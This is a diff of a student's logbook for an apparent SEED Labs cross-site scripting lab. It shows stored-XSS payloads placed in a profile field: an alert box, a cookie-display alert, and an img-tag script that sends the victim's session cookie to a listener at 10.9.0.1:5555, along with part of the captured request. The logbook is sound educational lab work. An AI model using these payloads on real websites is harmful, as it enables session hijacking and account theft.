@@ -1,35 +1,43 @@
+# Loogbook 7 - Cross-Site Scripting (XSS) Attack Lab
+
 ## Question 1
 
-### Task 1
+### Task 1 - Posting a Malicious Message to Display an Alert Window
 
 For this task we inserted the following script:
 
 ```javascript
 <script>alert('XSS');</script>
 ```
+
 Into the brief description  on the profile in order to embed the script in the profile as expected for this task.
 We injected the script using alice whose password is seedalice. Then switch users to see if the attack was successful and using bob we verified that the script was correctly executed since an alert window appeared with "XSS" written.
 
-![image](Assets/Task1.png)
+![image](assets/logbook7/task1.png)
 
-### Task 2
+### Task 2 - Posting a Malicious Message to Display Cookies
 
 In this task we also need to embed a script in the user profile. However, differently from the previous one the alert will contain the session cookies of the victim.
+
 The script used for this task is as follows:
+
 ```javascript
 <script>alert(document.cookie);</script>
 ```
+
 We inputted the script into the brief description section of alice's profile. Then used bob to verify the success of the attack.
 
-![image](Assets/Task2.png)
+![image](assets/logbook7/task2.png)
 
-### Task 3
+### Task 3 - Stealing Cookies from the Victim’s Machine
 
 Like in the previous task we have to embed the script in alice's profile and confirm the success of the attack using bob.
 The script used for this task:
+
 ```javascript
 <script>document.write('<img src=http://10.9.0.1:5555?c='+ escape(document.cookie) + '   >');</script>
 ```
+
 Unlike the other task to confirm the attack's success, we needed to listen to port 5555 where we received the get request made using the script.
 
 ```bash
@@ -45,7 +53,7 @@ Accept-Encoding: gzip, deflate
 Connection: keep-alive
 Referer: http://www.seed-server.com/profile/alice
 ```
-![image](Assets/Task3.png)
 
+![image](assets/logbook7/task3.png)
 
-### Task 4 
+### Task 4
